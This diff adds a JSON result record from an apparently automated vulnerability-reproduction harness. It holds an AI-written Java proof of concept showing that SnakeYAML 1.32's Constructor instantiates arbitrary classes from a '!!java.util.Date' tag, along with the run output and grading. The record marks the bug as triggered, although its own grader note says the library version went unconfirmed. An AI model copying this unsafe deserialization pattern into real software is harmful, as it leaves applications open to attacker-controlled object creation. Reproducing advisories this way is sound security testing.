@@ -1,0 +1,57 @@
+{
+ "eid": "sentinel-snakeyaml-1.32",
+ "component": "org.yaml:snakeyaml",
+ "version": "1.32",
+ "fixed": "2.0",
+ "verdict": "triggered",
+ "attempts": [
+  {
+   "eid": "sentinel-snakeyaml-1.32",
+   "attempt": 1,
+   "usage": {
+    "completion_tokens": 11432,
+    "completion_tokens_details": {
+     "reasoning_tokens": 10560,
+     "text_tokens": 871
+    },
+    "prompt_tokens": 1418,
+    "prompt_tokens_details": {
+     "cached_tokens": 512,
+     "image_tokens": 0,
+     "text_tokens": 1418
+    },
+    "total_tokens": 12850
+   },
+   "finish_reason": "stop",
+   "elapsed": 56.4,
+   "plan": {
+    "surface": "new Yaml(new Constructor()) deserialization of untrusted YAML (org.yaml.snakeyaml 1.32 Constructor)",
+    "files": [
+     {
+      "path": "Repro.java",
+      "content": "import org.yaml.snakeyaml.Yaml;\nimport org.yaml.snakeyaml.constructor.Constructor;\nimport java.util.Date;\n\npublic class Repro {\n    public static void main(String[] args) {\n        String libVersion = \"unknown\";\n        try {\n            Package pkg = Yaml.class.getPackage();\n            if (pkg != null) {\n                String v = pkg.getImplementationVersion();\n                if (v == null) v = pkg.getSpecificationVersion();\n                if (v != null) libVersion = v;\n            }\n            if (\"unknown\".equals(libVersion)) {\n                Package pkg2 = new Yaml().getClass().getPackage();\n                if (pkg2 != null) {\n                    String v2 = pkg2.getImplementationVersion();\n                    if (v2 == null) v2 = pkg2.getSpecificationVersion();\n                    if (v2 != null) libVersion = v2;\n                }\n            }\n        } catch (Throwable t) {\n        }\n        System.out.println(\"LIBVERSION=\" + libVersion);\n\n        String payload = \"!!java.util.Date {}\";\n        System.out.println(\"PAYLOAD=\" + payload);\n\n        String result = \"NO_FAULT\";\n        boolean instantiated = false;\n        try {\n            Yaml yaml = new Yaml(new Constructor());\n            Object obj = yaml.load(payload);\n            if (obj instanceof Date) {\n                instantiated = true;\n                result = \"ARBITRARY_CLASS_INSTANTIATED\";\n                System.out.println(\"LOADED_CLASS=\" + obj.getClass().getName());\n            } else if (obj != null) {\n                System.out.println(\"LOADED_CLASS=\" + obj.getClass().getName());\n                result = \"NO_FAULT\";\n            } else {\n                System.out.println(\"LOADED_NULL=true\");\n                result = \"NO_FAULT\";\n            }\n        } catch (Throwable t) {\n            System.out.println(\"EXCEPTION_CLASS=\" + t.getClass().getName());\n            String msg = t.getMessage();\n            if (msg != null) {\n                msg = msg.replace('\\n', ' ').replace('\\r', ' ');\n                System.out.println(\"EXCEPTION_MSG=\" + msg);\n            }\n            result = \"REJECTED_BY_LIBRARY\";\n        }\n        System.out.println(\"INSTANTIATED=\" + instantiated);\n        System.out.println(\"RESULT=\" + result);\n    }\n}\n"
+     }
+    ],
+    "run": {
+     "kind": "java",
+     "main_class": "Repro"
+    },
+    "expect": {
+     "fault_token": "ARBITRARY_CLASS_INSTANTIATED",
+     "why": "SnakeYAML 1.32's Constructor does not restrict types; loading !!java.util.Date {} instantiates java.util.Date, proving arbitrary class instantiation."
+    },
+    "rationale": "The advisory states that new Yaml(new Constructor(...)) accepts attacker-controlled YAML and can instantiate arbitrary types. We reproduce this by parsing a YAML document tagged with !!java.util.Date against SnakeYAML 1.32. If the returned object is a java.util.Date, the library performed arbitrary class instantiation; version 2.0 would block/reject it. The program reports LIBVERSION from the library package metadata and prints a token based on the observed load result."
+   },
+   "rc": 0,
+   "elapsed_run": 0.59,
+   "stdout": "LIBVERSION=unknown\r\nPAYLOAD=!!java.util.Date {}\r\nLOADED_CLASS=java.util.Date\r\nINSTANTIATED=true\r\nRESULT=ARBITRARY_CLASS_INSTANTIATED\r\n",
+   "stderr": "",
+   "grade": "fault",
+   "token": "ARBITRARY_CLASS_INSTANTIATED",
+   "why": "LIBVERSION=unknown does not match 1.32"
+  }
+ ],
+ "token": "ARBITRARY_CLASS_INSTANTIATED",
+ "attempt_used": 1,
+ "wall_s": 57.0
+}
